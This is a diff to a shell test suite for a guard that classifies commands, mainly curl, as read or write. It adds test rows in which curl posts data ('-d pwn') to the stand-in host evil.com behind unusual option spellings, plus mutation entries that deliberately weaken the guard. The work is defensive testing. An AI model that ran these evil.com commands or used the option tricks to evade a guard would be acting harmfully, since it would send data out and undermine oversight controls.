@@ -1244,6 +1244,11 @@ selftest() {
     c WRITE curl "$st/clone" --pro http://p:8080 -d x http://127.0.0.1:8080/
     c WRITE curl "$st/clone" --ur https://evil.com -d x http://127.0.0.1:8080/
     c WRITE curl "$st/clone" --data-r -o https://evil.com http://127.0.0.1:8080/
+    c WRITE curl "$st/clone" --proxy-header -o -d pwn https://evil.com
+    c WRITE curl "$st/clone" --user-a -o -d pwn https://evil.com
+    c WRITE curl "$st/clone" --output-dir -o -d pwn https://evil.com
+    c WRITE curl "$st/clone" -r -o -d pwn https://evil.com
+    c READ curl "$st/clone" -fsSI --proto '=https' --tlsv1.2 --connect-timeout 10 --max-time 30 https://x
     printf '  %s guard rows\n' "$((pass))"
     selftest_runner
     selftest_stub
@@ -2311,7 +2316,8 @@ gh_workflow_run_read         lib_write_guard.sh  s/|workflow:view|workflow:list|
 cargo_publish_read           lib_write_guard.sh  s/echo "WRITE cargo publish (no --dry-run)"/echo READ/
 cargo_install_anywhere       lib_write_guard.sh  s/echo "WRITE cargo install into \$root (outside the state dir)"/echo READ/
 cargo_toolchain_is_sub       lib_write_guard.sh  s/+\*|-q|--quiet/-q|--quiet/
-curl_body_is_a_read          lib_write_guard.sh  s/-d|-d?\*|--data\*/-zz|--zz/
+curl_body_is_a_read          lib_write_guard.sh  s/\[ -n "\$why" \] || why="WRITE curl \${a%%=\*} (a body or an upload)"/:/
+curl_unknown_is_a_read       lib_write_guard.sh  s/unsafe=1; \[ -n "\$why" \] || why="WRITE curl \$a (unknown option)"/:/
 ssh_is_a_read                lib_write_guard.sh  s/ssh|scp|sftp) v="WRITE/ssh|scp|sftp) v="READ/
 stub_runs_a_write            lib_write_guard.sh  s/^        READ) exec "\$real" "\$@" ;;$/        *) exec "$real" "$@" ;;/
 stub_records_nothing         lib_write_guard.sh  s/>> "\${WG_CALLS:?}"/> \/dev\/null/
